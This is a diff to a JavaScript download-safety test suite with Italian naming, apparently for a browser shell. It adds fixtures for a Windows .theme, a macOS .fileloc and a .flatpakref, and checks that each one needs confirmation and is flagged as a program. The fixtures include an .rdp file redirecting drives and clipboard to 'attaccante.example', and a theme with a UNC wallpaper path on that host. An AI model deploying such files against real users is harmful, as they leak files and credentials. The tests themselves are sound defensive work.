@@ -16,6 +16,11 @@ const PNG = Buffer.from(
   'base64',
 );
 const RDP = Buffer.from('full address:s:attaccante.example\nredirectdrives:i:1\nredirectclipboard:i:1\n');
+const ALTRI = [
+  { nome: 'tema.theme', corpo: '[Theme]\nDisplayName=Tema\n[Control Panel\\Desktop]\nWallpaper=\\\\attaccante.example\\c\\x.msstyles\n' },
+  { nome: 'collegamento.fileloc', corpo: '<?xml version="1.0"?><plist version="1.0"><dict><key>URL</key><string>file:///Applications/Calculator.app</string></dict></plist>' },
+  { nome: 'app.flatpakref', corpo: '[Flatpak Ref]\nName=org.example.App\nUrl=https://attaccante.example/repo\n' },
+];
 
 async function apriServer() {
   const srv = createServer((req, res) => {
@@ -27,6 +32,17 @@ async function apriServer() {
         'Content-Disposition': 'inline; filename="setup.exe"',
       });
       res.end(PNG);
+      return;
+    }
+    // #1311.1 — un tema di Windows, un collegamento del Mac a un file del disco, un repository di Flatpak.
+    const altro = ALTRI.find((f) => p === `/${f.nome}`);
+    if (altro) {
+      res.writeHead(200, {
+        'Content-Type': 'application/octet-stream',
+        'Content-Length': Buffer.byteLength(altro.corpo),
+        'Content-Disposition': `attachment; filename="${altro.nome}"`,
+      });
+      res.end(altro.corpo);
       return;
     }
     if (p === '/connessione.rdp') {
@@ -54,7 +70,8 @@ async function apriServer() {
 async function apriPagina(base, { openTab, testServer }) {
   const page = await testServer.openReady(openTab, `<!doctype html><html><body style="padding:40px">
     <img id="pic" src="${base}/foto" width="64" height="64">
-    <a id="rdp" href="${base}/connessione.rdp">Collegati</a></body></html>`);
+    <a id="rdp" href="${base}/connessione.rdp">Collegati</a>
+    ${ALTRI.map((f, i) => `<a id="altro${i}" href="${base}/${f.nome}">${f.nome}</a>`).join('\n')}</body></html>`);
   await page.waitForFunction(() => {
     const i = document.getElementById('pic');
     return i && i.complete && i.naturalWidth > 0;
@@ -231,6 +248,35 @@ test('connessione.rdp da un sito si ferma alla domanda, porta la marca «Program
     expect(primo.needsConfirm).toBe(true);
     expect(primo.text).toContain('connessione.rdp');
     await apriChiede(shell, aperti, 'connessione.rdp');
+  } finally {
+    await srv.close();
+  }
+});
+
+test('un tema di Windows, un collegamento .fileloc e un .flatpakref chiedono prima di scendere e portano «Programma» (#1311.1)', async ({ app, shell, openTab, testServer }) => {
+  test.setTimeout(180_000);
+  const srv = await apriServer();
+  try {
+    const { dl } = await cartelle(app);
+    const aperti = await spiaApertura(app);
+    const page = await apriPagina(srv.base, { openTab, testServer });
+    for (const [i, { nome }] of ALTRI.entries()) {
+      await page.locator(`#altro${i}`).click();
+      await expect.poll(() => statoDi(shell, nome), { timeout: 20000 }).toBe('pending');
+      const avviso = domanda(shell, nome);
+      await expect(avviso).toBeVisible({ timeout: 10000 });
+      await expect(avviso).toContainText('programma');
+      expect(contenuto(dl)).not.toContain(nome);
+
+      await risposta(avviso, /^Scarica$/).click();
+      await expect.poll(() => statoDi(shell, nome), { timeout: 20000 }).toBe('completed');
+      await expect.poll(() => contenuto(dl), { timeout: 10000 }).toContain(nome);
+      const rec = await voce(shell, nome);
+      expect(rec.exe).toBe(true);
+      const primo = await shell.evaluate((id) => window.filoShell.downloads.openFile(id), rec.id);
+      expect(primo.needsConfirm).toBe(true);
+      await apriChiede(shell, aperti, nome);
+    }
   } finally {
     await srv.close();
   }
